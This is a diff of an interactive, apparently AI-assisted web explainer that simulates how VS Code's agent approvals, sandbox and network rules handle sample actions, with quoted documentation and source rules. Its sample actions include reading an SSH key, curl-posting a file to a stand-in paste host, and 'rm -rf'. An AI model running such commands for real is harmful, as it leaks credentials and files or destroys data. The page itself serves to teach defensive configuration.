-    <p class="src" style="margin-top:14px">Step names come from <a href="https://code.visualstudio.com/docs/agents/run/security#_recommended-security-baseline">Recommended security baseline</a>.</p>
+    <p class="src">Check <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_check-platform-availability">platform requirements</a>, <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_install-missing-sandbox-dependencies">Linux dependencies</a> and <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_configure-network-access">Windows proxy requirements</a> on the machine running the commands.</p>
+    <div id="plat" data-evidence="platwhere nosilent notvm"><p class="src">If a required dependency is missing, VS Code does not silently run commands without sandboxing.</p></div>
   </section>
 
   <section id="sources">
     <div class="ph"><h2 id="h-sources"><a class="sec-link" href="#h-sources">Sources</a></h2></div>
     <ul class="srcs">
       <li><a href="https://code.visualstudio.com/docs/agents/concepts/trust-and-safety">Trust and safety for AI agents</a></li>
-      <li><a href="https://code.visualstudio.com/docs/agents/run/approvals">Approvals and permission levels</a></li>
-      <li><a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing">Agent sandboxing</a></li>
-      <li><a href="https://code.visualstudio.com/docs/agents/run/security">AI security in VS Code</a></li>
-      <li><a href="https://code.visualstudio.com/docs/agents/run/review-code-edits">Review code edits</a></li>
-      <li><a href="https://code.visualstudio.com/docs/agents/run/manage-mcp-servers">Manage MCP servers</a></li>
+      <li><a href="https://code.visualstudio.com/docs/agents/run/approvals">Approvals and permissions</a></li>
+      <li><a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing">Sandbox Copilot agent sessions</a></li>
+      <li><a href="https://code.visualstudio.com/docs/agents/run/security">Secure development with AI</a></li>
+      <li><a href="https://code.visualstudio.com/docs/agents/run/review-code-edits">Review and revert agent changes</a></li>
+      <li><a href="https://code.visualstudio.com/docs/agents/run/manage-mcp-servers">Manage and troubleshoot MCP servers</a></li>
       <li><a href="https://code.visualstudio.com/docs/editing/workspaces/workspace-trust">Workspace Trust</a></li>
-      <li><a href="https://github.com/microsoft/vscode/tree/d03edc4b18d687c45af067195bad9544b5b07475">VS Code source code</a>, commit <code>d03edc4</code> of 15 Nov 2026</li>
-      <li><a href="https://github.com/github/copilot-sdk/tree/v1.0.33-preview.0">GitHub Copilot SDK source code</a>, preview release <code>v1.0.33-preview.0</code></li>
+      <li><a href="https://github.com/microsoft/vscode/tree/1.150.0">VS Code 1.150.0 source</a> · <a href="https://github.com/microsoft/vscode/blob/1.150.0/package.json#L120">Copilot SDK version</a></li>
     </ul>
-    <p class="src" style="margin-top:14px">Documentation and source code checked on 28 Nov 2026.</p>
   </section>
+  </main>
 
   <footer>
     <p class="ai-note"><b>Made with AI</b><span>This page was written with the help of AI. Its content has not necessarily been fully quality checked by a human.</span></p>
@@ -273,8 +304,9 @@ a.sec-link:focus-visible{outline:2px solid currentColor;outline-offset:3px;borde
 "use strict";
 var D="https://code.visualstudio.com/docs/";
 var S={ts:"agents/concepts/trust-and-safety",ap:"agents/run/approvals",sb:"agents/run/agent-sandboxing",se:"agents/run/security",rv:"agents/run/review-code-edits",mcp:"agents/run/manage-mcp-servers",wt:"editing/workspaces/workspace-trust"};
-var N={ts:"Trust and safety",ap:"Approvals",sb:"Agent sandboxing",se:"AI security",rv:"Review code edits",mcp:"Manage MCP servers",wt:"Workspace Trust",src:"VS Code source code",sdk:"GitHub Copilot SDK source code"};
+var N={ts:"Trust and safety",ap:"Approvals",sb:"Agent sandboxing",se:"AI security",rv:"Review code edits",mcp:"Manage MCP servers",wt:"Workspace Trust",src:"VS Code source code",sdk:"Copilot SDK, line 12661"};
 /* Every quote is checked word for word against the source. See vscode-guardrails.factcheck.md. */
+var SDK="https://app.unpkg.com/@microsoft/copilot-sdk@2.0.10-unstable.48192117278.g64d038d/files/dist/generated/session-events.d.ts";
 var Q={
 restricted:["wt","Opening a workspace in restricted mode disables agents in that workspace."],
 trustcert:["ts","Trust permits access or execution; it doesn't certify that every result or action is safe."],
@@ -288,18 +320,18 @@ besteffort:["ts","Auto-approval rules use best-effort command parsing. A command
 fetchonce:["ap","Review the destination in the web fetch prompt.",D+"agents/run/approvals#_url-approval"],
 fetchcontent:["ap","Approving the request doesn't mean you trust the content the site returns.",D+"agents/run/approvals#_url-approval"],
 sensitive:["rv","uses glob patterns to request confirmation before an edit is saved."],
-envdefault:["src","'**/{package.json,server.xml,build.rs,web.config,.gitattributes,.env,Cargo.toml}': false,","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/chat/common/chatSettings.ts#L141"],
-assistedwrite:["src","return attributePermissionResult({ kind: 'approve-once' }, 'assisted_approval');","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/copilot/copilotAgentSession.ts#L8741-L8772"],
+envdefault:["src","'**/{package.json,server.xml,build.rs,web.config,.gitattributes,.env,Cargo.toml}': false,","https://github.com/microsoft/vscode/blob/c1c08d4bc39acf595a956a93846b9cd257d466af/src/vs/platform/chat/common/chatSettings.ts#L150"],
+assistedwrite:["src","return attributePermissionResult({ kind: 'approve-once' }, 'assisted_approval');","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/copilot/copilotAgentSession.ts#L9876-L9907"],
 privs:["ap","Sandboxing limits which files a terminal command can read or change and which network destinations it can reach."],
 sboff:["sb","The default is off."],
 cwd:["sb","The working directory is writable by default, but it isn't the only location the sandbox can access."],
-ssh:["ts","It protects sensitive locations, such as SSH keys and shell configuration, and applies to child processes such as package managers and build scripts."],
+ssh:["ts","protecting sensitive locations such as SSH keys"],
 netopen:["sb","Turning on sandboxing doesn't block outbound network access by default."],
 netblock:["sb","To block outbound access, set chat.agent.sandbox.network.allowNetwork to false.",D+"agents/run/agent-sandboxing#_configure-network-access"],
 escask:["sb","If the command can't run inside the sandbox, the agent can request Allow Outside Sandbox when your settings and organization permit it."],
 escoff:["sb","requests to run outside the sandbox fail instead of prompting."],
 escyes:["sb","Approving execution outside the sandbox removes its file and network restrictions for that operation."],
-notcovered:["ts","The agent's read, edit, and write tools use VS Code's permission system directly.",D+"agents/concepts/trust-and-safety#:~:text=read%2C%20edit%2C%20and%20write%20tools"],
+notcovered:["ts","Built-in file tools stay outside the process sandbox"],
 indep:["ap","For example, even with Allow all, a command can't write to a folder the sandbox marks read-only."],
 keep:["rv","Pending edits are already saved to disk, so running your application or tests uses the changed files.",D+"agents/run/review-code-edits#_review-pending-edits-with-the-working-set"],
 workingSet:["rv","Editor working set is experimental and might change or be removed.",D+"agents/run/review-code-edits#_configure-review-controls"],
@@ -309,34 +341,34 @@ noundo:["ts","Stopping a request or restoring workspace files doesn't reverse co
 notvm:["sb","Sandboxing isn't a virtual machine, a user-account boundary, or a replacement for endpoint security.",D+"agents/run/agent-sandboxing#:~:text=virtual%20machine%2C%20a%20user%2Daccount%20boundary"],
 devtool:["sb","It permits reading tool directories on PATH, toolchain directories, developer-tool configuration and caches, including registry tokens."],
 nosilent:["sb","If a required operating system dependency is missing, commands don't silently run without sandboxing."],
-worktree:["ts","It doesn't restrict commands, network access, or access to other files.",D+"agents/concepts/trust-and-safety#:~:text=restrict%20commands%2C%20network%20access"],
+worktree:["ts","separates code changes, not command or network access."],
 ext:["wt","Workspace Trust can't prevent a malicious extension from executing code and ignoring Restricted Mode.",D+"editing/workspaces/workspace-trust#:~:text=prevent%20a%20malicious%20extension"],
 mcp:["mcp","In a trusted workspace, they can start without a separate MCP trust prompt, including after configuration changes."],
 mcprestricted:["mcp","Restricted mode prevents these servers from starting.",D+"agents/run/manage-mcp-servers#_mcp-server-trust"],
 platwhere:["sb","For a remote agent session, prerequisites and paths refer to the remote machine, not the computer displaying chat."],
-fatigue:["ts","Repeatedly approving commands can cause you to pay less attention to what you're approving, especially during long agent sessions."],
-rulecat:["src","cat: true","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/terminal/common/autoApprove/defaultAutoApproveRules.ts#L32-L39"],
-rulerm:["src","rm: false","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/terminal/common/autoApprove/defaultAutoApproveRules.ts#L211"],
-rulecurl:["src","curl: false","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/terminal/common/autoApprove/defaultAutoApproveRules.ts#L229-L230"],
-gitstatus:["src","'/^git(\\\\s+(-(?-i:C)\\\\s+\\\\S+|--no-pager))*\\\\s+status\\\\b/': true,","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/terminal/common/autoApprove/gitAutoApproveRules.ts#L13"],
-assistedcond:["src","if (recommendation === 'approve' && !requiresUserConfirmation && !requestSandboxBypass) {","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/copilot/copilotAgentSession.ts#L8741"],
-shellrule:["src","if (result !== 'approved' || writeDestinations.length === 0) {","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/sessionPermissions.ts#L707-L720"],
-envoverride:["src","patterns[pattern] = isApproved === true;","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/chat/common/chatSettings.ts#L151-L163"],
-writeauto:["src","if (this._isEditAutoApproved(writeResources, workingDirectories)) {","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/sessionPermissions.ts#L371-L377"],
-sbonly:["src","if (enabledRaw !== AgentSandboxEnabledValue.On) {","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/copilot/sandboxConfigForSdk.ts#L139-L141"],
-netfwd:["src","...(typeof allowNetwork === 'boolean' ? { allowOutbound: allowNetwork } : {}),","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/copilot/sandboxConfigForSdk.ts#L187"],
-bypassfwd:["src","const allowBypass = sandbox?.[AgentHostSandboxKey.AllowUnsandboxedCommands];","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/copilot/sandboxConfigForSdk.ts#L160"],
-fetchbypass:["sdk","True when the tool is asking to run this URL fetch outside the sandbox, after the network policy denied the approved URL or the sandbox proxy could not reach it (host opted in via sandbox.allowBypass).","https://github.com/github/copilot-sdk/blob/v1.0.33-preview.0/nodejs/src/generated/session-events.ts#L12840-L12842"],
-fetchgrant:["sdk","This is a request, not a grant: the fetch runs only if the user approves this permission request.","https://github.com/github/copilot-sdk/blob/v1.0.33-preview.0/nodejs/src/generated/session-events.ts#L12840-L12842"],
+rulecat:["src","cat: true","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/terminal/common/autoApprove/defaultAutoApproveRules.ts#L32-L39"],
+rulerm:["src","rm: false","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/terminal/common/autoApprove/defaultAutoApproveRules.ts#L211"],
+rulecurl:["src","curl: false","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/terminal/common/autoApprove/defaultAutoApproveRules.ts#L229-L230"],
+gitstatus:["src","'/^git(\\\\s+(-(?-i:C)\\\\s+\\\\S+|--no-pager))*\\\\s+status\\\\b/': true,","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/terminal/common/autoApprove/gitAutoApproveRules.ts#L13"],
+assistedcond:["src","if (recommendation === 'approve' && !requiresUserConfirmation && !requestSandboxBypass) {","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/copilot/copilotAgentSession.ts#L9868-L9876"],
+shellrule:["src","if (result !== 'approved' || writeDestinations.length === 0) {","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/sessionPermissions.ts#L731-L749"],
+envoverride:["src","patterns[pattern] = isApproved === true;","https://github.com/microsoft/vscode/blob/c1c08d4bc39acf595a956a93846b9cd257d466af/src/vs/platform/chat/common/chatSettings.ts#L160-L171"],
+writeauto:["src","if (this._isEditAutoApproved(writeResources, workingDirectories)) {","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/sessionPermissions.ts#L383-L390"],
+sbonly:["src","if (enabledRaw !== AgentSandboxEnabledValue.On) {","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/copilot/sandboxConfigForSdk.ts#L139-L142"],
+netfwd:["src","...(typeof allowNetwork === 'boolean' ? { allowOutbound: allowNetwork } : {}),","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/copilot/sandboxConfigForSdk.ts#L186-L190"],
+bypassfwd:["src","const allowBypass = sandbox?.[AgentHostSandboxKey.AllowUnsandboxedCommands];","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/copilot/sandboxConfigForSdk.ts#L161-L172"],
+fetchbypass:["sdk","True when the tool is asking to run this URL fetch outside the sandbox, after the network policy denied the approved URL or the sandbox proxy could not reach it (host opted in via sandbox.allowBypass).",SDK+"#:~:text=asking%20to%20run%20this%20URL%20fetch%20outside%20the%20sandbox"],
+fetchgrant:["sdk","This is a request, not a grant: the fetch runs only if the user approves this permission request.",SDK+"#:~:text=asking%20to%20run%20this%20URL%20fetch%20outside%20the%20sandbox"],
 allsens:["rv","Allow all, global auto-approval, or an applicable saved approval for the exact file can allow an edit without another prompt."],
-sandboxauto:["src","Auto-approve shell commands that run sandboxed by default","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/copilot/copilotAgentSession.ts#L8886-L8894"],
+judgecheck:["src","const canAutoApprove = !managedApprovalRequired && !requiresUserConfirmation;","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/copilot/copilotAgentSession.ts#L9868-L9871"],
+sandboxauto:["src","if (canAutoApprove && !this._launchPlan.hasScopedEditSurface && isShellRequest && !shellReadOnly && !requestSandboxBypass && await this._sandbox.isShellSandboxedByDefault()) {","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/copilot/copilotAgentSession.ts#L10024-L10040"],
 mcpbroad:["se","Extensions, plugins, MCP servers, skills, and hooks can include code that runs in your environment."],
 mcpsb:["sb","They sandbox MCP and language servers started or managed for the session."],
 mcpown:["sb","These controls don't cover servers you start independently.",D+"agents/run/agent-sandboxing#:~:text=cover%20servers%20you%20start%20independently"],
 creds:["sb","They let sandboxed processes use your credentials for HTTPS Git operations and the GitHub CLI.",D+"agents/run/agent-sandboxing#:~:text=They%20let%20sandboxed%20processes%20use%20your%20credentials"],
 sensrules:["rv","These rules don't prevent file reads or protect against every write made through terminal commands or other tools.",D+"agents/run/review-code-edits#:~:text=These%20rules%20don%27t%20prevent%20file%20reads"],
 sessbypass:["sb","A session-wide bypass also removes those restrictions from subsequent terminal commands until you turn sandboxing back on.",D+"agents/run/agent-sandboxing#:~:text=A%20session%2Dwide%20bypass%20also%20removes"],
-bypass:["src","Sandbox bypass requires confirmation","https://github.com/microsoft/vscode/blob/d03edc4b18d687c45af067195bad9544b5b07475/src/vs/platform/agentHost/node/sessionPermissions.ts#L253-L292"]
+bypass:["src","Sandbox bypass requires confirmation","https://github.com/microsoft/vscode/blob/1.150.0/src/vs/platform/agentHost/node/sessionPermissions.ts#L256-L300"]
 };
 function esc(s){return s.replace(/&/g,"&amp;").replace(/</g,"&lt;")}
 function qlink(id){
@@ -349,50 +381,62 @@ function qlink(id){
 function quote(id){return '<blockquote>&ldquo;'+esc(Q[id][1])+'&rdquo; <a href="'+qlink(id)+'">'+N[Q[id][0]]+'</a></blockquote>'}
 
 var ACTS=[
- {id:"status",kind:"term",cmd:"git status",what:"Look at the repo",done:"The command can report repository status."},
- {id:"rm",kind:"term",cmd:"rm -rf dist",what:"Delete a folder in the project",done:"The command can remove dist from the project."},
- {id:"ssh",kind:"term",cmd:"cat ~/.ssh/example_key",what:"Read an example SSH key",done:"The command can read the file if it exists and your account has access."},
- {id:"curl",kind:"term",cmd:"curl -d @notes.txt https://paste.example",what:"Send a file to another server",done:"The command can attempt to send notes.txt to the example destination."},
- {id:"env",kind:"edit",cmd:"edit .env",what:"Edit a project .env file with the built-in edit tool",done:"The edit can change .env on disk before review."},
- {id:"fetch",kind:"fetch",cmd:"fetch https://example.com/docs",what:"Read a web page, using the fetch tool",done:"A successful fetch can add untrusted page content to the chat."},
- {id:"mcp",kind:"mcp",cmd:"mcp: create_issue",what:"Call a tool on a local MCP server",done:"The server can attempt to create the issue with its available permissions and network access."}
+ {id:"status",kind:"term",cmd:"git status",what:"Check repository status",done:"Git can report changes in the project."},
+ {id:"rm",kind:"term",cmd:"rm -rf dist",what:"Delete the dist folder",done:"The command can delete dist and its contents."},
+ {id:"ssh",kind:"term",cmd:"cat ~/.ssh/example_key",what:"Read an example SSH key",done:"The key can be read if your account has access."},
+ {id:"curl",kind:"term",cmd:"curl -d @notes.txt https://paste.example",what:"Send notes.txt to paste.example",done:"The command can try to send notes.txt to paste.example."},
+ {id:"env",kind:"edit",cmd:"edit .env",what:"Edit .env with the built-in file tool",done:"The edit can change .env on disk before review."},
+ {id:"fetch",kind:"fetch",cmd:"fetch https://example.com/docs",what:"Fetch example.com/docs",done:"The fetch can bring untrusted content into chat."},
+ {id:"mcp",kind:"mcp",cmd:"mcp: create_issue",what:"Create an issue via a local MCP server",done:"The server can contact the issue service. The service still checks access."}
 ];
 /* The VS Code setting behind a control, and the docs page that names it. */
 var SETS={level:["chat.defaultConfiguration","ap","New-session default (approvals)"],env:["chat.tools.edits.autoApprove","rv"],sandbox:["chat.agent.sandbox.enabled","sb","New-session default"],net:["chat.agent.sandbox.network.allowNetwork","sb"],esc:["chat.agent.sandbox.allowUnsandboxedCommands","sb"]};
 var OPTS={
  trust:[["trusted","Trusted"],["restricted","Restricted Mode"]],
  level:[["manual","Manual"],["assisted","Assisted"],["all","Allow all"]],
- judge:[["yes","Yes"],["no","No"]],
+ judge:[["no","Ask me"],["yes","Approve"]],
  env:[["on","Ask first (default)"],["off","Allow"]],
  sandbox:[["off","Off"],["on","On"]],
  net:[["open","Allowed"],["blocked","Blocked"]],
  esc:[["ask","May ask"],["never","Never"]],
- answer:[["yes","Yes"],["no","No"]],
- retry:[["yes","Yes"],["no","No"]]
+ answer:[["yes","Allow once"],["no","Decline"]],
+ retry:[["yes","Allow outside once"],["no","Decline"]]
 };
-var DEFAULTS={trust:"trusted",level:"manual",judge:"yes",env:"on",sandbox:"off",net:"open",esc:"ask",answer:"yes",retry:"yes"};
+var DEFAULTS={trust:"trusted",level:"manual",judge:"no",env:"on",sandbox:"off",net:"open",esc:"ask",answer:null,retry:null};
 var PRESETS=[
- ["Manual, trusted workspace",{}],
- ["Allow all, no sandbox",{level:"all"}],
- ["Sandbox, outbound blocked",{sandbox:"on",net:"blocked",esc:"never"}]
+ ["Manual, sandbox off",{}],
+ ["Allow all, sandbox off",{level:"all"}],
+ ["Manual, sandbox on, no outbound or retries",{sandbox:"on",net:"blocked",esc:"never"}]
 ];
 var st=Object.assign({act:"curl"},DEFAULTS);
 
-/* The rules. Each gate returns a state, a sentence and the quotes behind it. */
+// A one-time decision belongs only to the action and settings that requested it.
+function change(name,value){
+  if(name==="preset") Object.assign(st,DEFAULTS,PRESETS[value][1]);
+  else {
+    st[name]=value;
+    if(name!=="retry") st.retry=null;
+    if(name!=="answer"&&name!=="retry") st.answer=null;
+  }
+}
+
 function evaluate(s){
-  var a=ACTS.filter(function(x){return x.id===s.act})[0],term=a.kind==="term",g=[],asks=0;
+  var a=ACTS.find(function(x){return x.id===s.act}),term=a.kind==="term",g=[],requests=[];
   function push(gate,state,say,qs,tag){g.push({g:gate,state:state,say:say,qs:qs||[],tag:tag})}
+  function result(why){return {g:g,ran:!why,why:why,requests:requests,asks:requests.length,a:a}}
   function asked(gate,say,qs,tag){
-    asks++;
-    var answer=gate==="sandbox"?s.retry:s.answer;
-    push(gate,answer==="yes"?"ask":"stop",say+(answer==="yes"?" You say yes.":" You say no."),qs,tag);
-    return answer==="yes";
+    var name=gate==="sandbox"?"retry":"answer";
+    requests.push(name);
+    var answer=s[name];
+    var state=answer==="yes"?"ask":answer==="no"?"stop":"pending";
+    push(gate,state,say+(state==="stop"?" You declined.":""),qs,tag);
+    return state==="ask";
   }
   // 1 trust
   if(s.trust==="restricted"){
     if(a.id==="mcp") push("trust","stop","Restricted Mode disables agents and prevents this workspace-configured MCP server from starting.",["restricted","mcprestricted"]);
     else push("trust","stop","The workspace is in Restricted Mode, so agents are turned off.",["restricted"]);
-    return{g:g,ran:false,why:"trust",asks:0,a:a};
+    return result("trust");
   }
   push("trust","pass","The workspace is trusted, so the agent is allowed to work in it.",["trustcert"]);
   // 2 approval
@@ -402,29 +446,31 @@ function evaluate(s){
     else push("approval","pass","Allow all skips the ordinary tool approval.",["all"]);
   }
   else if(s.level==="assisted"){
-    if(s.judge==="no") ok=asked("approval","An AI reviewer checked the action and did not approve it, so VS Code asks you.",["assisted"]);
-    else if(a.id==="env"&&s.env==="on") push("approval","judge","An AI reviewer checked the action and approved it, so the .env rule is skipped.",["assisted","assistedcond","assistedwrite"]);
-    else push("approval","judge","An AI reviewer checked the action and approved it. VS Code does not ask you.",["assisted","assistedrisk"]);
+    if(s.judge==="no") ok=asked("approval","The simulated reviewer needs your decision.",["assisted","judgecheck"]);
+    else if(a.id==="env") push("approval","judge","In this example the AI reviewer approves the edit before the .env rule is checked.",["assisted","assistedcond","assistedwrite"]);
+    else push("approval","judge","In this example the AI reviewer approves the action without asking you.",["assisted","assistedrisk"]);
   }
-  else if(term&&s.sandbox==="on") push("approval","pass","VS Code auto-approves the initial attempt because the command is set to run inside the sandbox.",["runtime","sandboxauto"]);
+  else if(term&&s.sandbox==="on"&&(a.id==="rm"||a.id==="curl")) push("approval","pass","In this Manual session the runtime approves the initial sandboxed command before terminal rules are checked.",["runtime","sandboxauto","judgecheck"]);
   else if(a.id==="status") push("approval","pass","The default rules allow git status without prompting.",["gitstatus","termdefault"]);
   else if(a.id==="rm") ok=asked("approval","rm is on the built-in list of commands that need approval, so VS Code asks you.",["rulerm","termdefault"]);
-  else if(a.id==="ssh") push("approval","pass","cat is on the built-in list of read-only commands, so it runs without asking you.",["rulecat","termdefault","shellrule"]);
-  else if(term) ok=asked("approval","curl is on the built-in list of commands that need approval, so VS Code asks you.",["rulecurl","termdefault"]);
+  else if(a.id==="ssh") push("approval","pass","The built-in rule allows cat without a prompt. File access is a separate check.",["rulecat","termdefault","shellrule"]);
+  else if(term) ok=asked("approval","curl is on the built-in list of commands that need approval, so VS Code asks you.",["rulecurl","termdefault","besteffort"]);
   else if(a.id==="env"){
     if(s.env==="on") ok=asked("approval","A default rule covers .env, so VS Code asks before allowing the edit.",["envdefault","sensitive"]);
     else push("approval","pass","Your rule allows this .env edit without a prompt.",["sensitive","envoverride","writeauto"]);
   }
   else if(a.id==="mcp") ok=asked("approval","This MCP tool has no prior approval. VS Code asks before calling it.",["manual"]);
   else ok=asked("approval","VS Code asks you before fetching from this host.",["fetchonce"]);
-  if(!ok) return{g:g,ran:false,why:"no",asks:asks,a:a};
+  if(!ok) return result(s.answer==="no"?"no":"answer");
   // 3 sandbox
   if(a.id==="mcp"){
-    if(s.sandbox==="off") push("sandbox","open","The local server runs outside the agent sandbox. Its own permissions govern what it can do.",["sbonly","mcpbroad"]);
-    else push("sandbox","covered","Copilot started the server inside the agent sandbox. The outcome of the call depends on the server’s access.",["mcpsb","mcpown"]);
+    if(s.sandbox==="off") push("sandbox","open","The local server runs outside the agent sandbox. Its own permissions and connectivity apply.",["sbonly","mcpbroad"]);
+    else if(s.net==="blocked"){
+      push("sandbox","stop","The call reaches the local tool. The sandbox blocks the direct connection this server needs to create the issue.",["mcpsb","mcpown","netblock"],"inference");
+      return result("mcp-network");
+    } else push("sandbox","covered","Copilot started this server inside the sandbox. Its outbound connection is allowed.",["mcpsb","mcpown","netopen"]);
   } else if(a.id==="env"){
-    if(s.sandbox==="on") push("sandbox","pass","The edit stays within the default writable working directory. Step 2 covers the edit tool’s approval.",["cwd","notcovered"]);
-    else push("sandbox","open","Step 2 covers the edit tool’s approval.",["sboff","notcovered"]);
+    push("sandbox","outside","VS Code handles this built-in file edit through its own permission system.",["notcovered","sensitive"]);
   } else if(s.sandbox==="off"){
     if(a.id==="fetch") push("sandbox","open","The sandbox is off, which is the default, so no sandbox network rule applies to the fetch.",["sboff","sbonly"]);
     else push("sandbox","open","The sandbox is off, which is the default. The sandbox does not limit which files or network destinations the command can reach.",["sboff","privs"]);
@@ -435,17 +481,17 @@ function evaluate(s){
       else if(a.id==="curl") push("sandbox","pass","The outbound rule allows the command to attempt the transfer.",["netopen"]);
       else push("sandbox","pass","The sandbox permits access to the project folder."+(s.level==="all"?" Its limits still apply with Allow all.":""),s.level==="all"?["cwd","indep"]:["cwd"]);
     } else {
-      var bq=a.id==="ssh"?["ssh"]:web?["fetchbypass","netfwd"]:["netblock"];
+      var bq=a.id==="ssh"?["ssh"]:web?["fetchbypass","netfwd","netblock"]:["netblock"];
       var bs=a.id==="ssh"?"The sandbox blocks it. SSH keys are among the sensitive locations it protects.":web?"The example assumes the outbound policy blocks this fetch.":"The sandbox blocks outbound access for this command.";
       var tag=web?"inference":undefined;
       if(s.esc==="never"){
         push("sandbox","stop",bs+" Requests to run outside the sandbox are disabled.",bq.concat(web?["escoff","bypassfwd"]:["escoff"]),tag);
-        return{g:g,ran:false,why:"fence",asks:asks,a:a};
+        return result("fence");
       }
       var want=bs+(web?" In this example the fetch tool":" The example agent")+" requests a retry outside the sandbox.";
-      var wq=bq.concat(web?["fetchgrant"]:["escask"],["bypass"]);
-      ok=asked("sandbox",want,s.retry==="yes"?wq.concat(["escyes"]):wq,tag);
-      if(!ok) return{g:g,ran:false,why:"fence-no",asks:asks,a:a};
+      var wq=bq.concat(web?["fetchgrant"]:["escask"],["bypass","escyes"]);
+      ok=asked("sandbox",want,wq,tag);
+      if(!ok) return result(s.retry==="no"?"fence-no":"retry");
     }
   }
   // 4 afterwards
@@ -455,115 +501,119 @@ function evaluate(s){
     rm:["Git can recover a tracked file from an available revision. For deleted files outside Git, recovery depends on a backup or another copy.",["recover"]],
     ssh:["Undo cannot take back information the tool has already read.",["noundo"]],
     curl:["Restoring local files does not retract data already sent to a server.",["noundo"]],
-    fetch:["URL approval permits the request. Treat any returned content as untrusted, and remember the request has already reached the site if the fetch succeeded.",["fetchcontent","noundo"]],
+    fetch:["Treat returned content as untrusted. Restoring local files cannot undo a request that reached the site.",["fetchcontent","noundo"]],
     mcp:["If the tool created an issue, use the issue service’s recovery controls. Restoring the workspace leaves the external issue in place.",["external","noundo"]]
   }[a.id];
   push("review","after",review[0],review[1]);
-  return{g:g,ran:true,asks:asks,a:a};
+  return result();
 }
-var LABEL={pass:"Allowed",ask:"VS Code asks you",stop:"Stopped",judge:"AI reviewer approves",open:"Sandbox is off",covered:"Server is sandboxed",after:"If the action succeeds"};
+var LABEL={pass:"Allowed",ask:"You approved once",pending:"Waiting for you",stop:"Stopped",judge:"AI approval",open:"Sandbox off",covered:"Server sandboxed",outside:"Sandbox does not apply",after:"If successful"};
 function verdict(r){
-  if(!r.ran){
-    if(r.why==="trust") return["Simulated result: agents are disabled in this workspace.",""];
-    if(r.why==="fence") return["Simulated result: blocked by the sandbox.","Requests to run outside the sandbox are disabled."];
-    if(r.why==="fence-no") return["Simulated result: blocked by the sandbox.","You declined the request to run outside it."];
-    return["Simulated result: tool call stopped.","You declined the tool request."];
+  switch(r.why){
+    case "trust": return ["Agents disabled","Restricted Mode prevents this action."];
+    case "answer": return ["Tool approval needed",r.a.what+"?"];
+    case "no": return ["Tool call declined","You declined the request to "+r.a.what[0].toLowerCase()+r.a.what.slice(1)+"."];
+    case "mcp-network": return ["Tool call allowed, connection blocked","The local MCP server cannot reach the issue service."];
+    case "fence": return ["Blocked by the sandbox","Requests to run outside the sandbox are disabled."];
+    case "retry": return ["Blocked inside the sandbox",r.a.what+" without sandbox restrictions?"];
+    case "fence-no": return ["Blocked by the sandbox","You declined the retry outside the sandbox."];
   }
-  var approval=r.g[1].state,sandbox=r.g[2].state;
-  var how=approval==="judge"?"The AI reviewer approved the tool call.":approval==="ask"?"You approved the tool call.":"";
-  if(sandbox==="ask") how+=(how?" ":"")+"You approved the request to run outside the sandbox.";
-  if(!how) how="VS Code did not ask you.";
-  return["Simulated result: the action is permitted.",how+" "+r.a.done];
+  var approval=r.g[1].state;
+  var how=approval==="judge"?"AI reviewer approved":approval==="ask"?"You approved the tool call":"Allowed without asking you";
+  if(r.g[2].state==="ask"){
+    var first=approval==="judge"?"The AI reviewer approved the tool call. ":approval==="ask"?"You approved the tool call. ":"";
+    return ["You approved a retry outside the sandbox",first+r.a.done];
+  }
+  return [how,r.a.done];
 }
 
-var gatesEl=document.getElementById("gates"),bot=document.getElementById("bot"),timer=[],botGate=0;
-function positionBot(){
-  bot.style.transform="translateY("+(gatesEl.children[botGate].offsetTop+20)+"px)";
+function evidence(ids){
+  if(!ids.length)return "";
+  return '<details class="evidence"><summary>Evidence ('+ids.length+')</summary>'+ids.map(quote).join("")+'</details>';
 }
-function render(animate){
-  var r=evaluate(st),v=verdict(r),items=gatesEl.children,i,last=0;
-  timer.forEach(clearTimeout);timer=[];
-  var reduce=!animate||window.matchMedia("(prefers-reduced-motion: reduce)").matches;
-  var byGate={};r.g.forEach(function(x){byGate[x.g]=x});
-  function show(i){
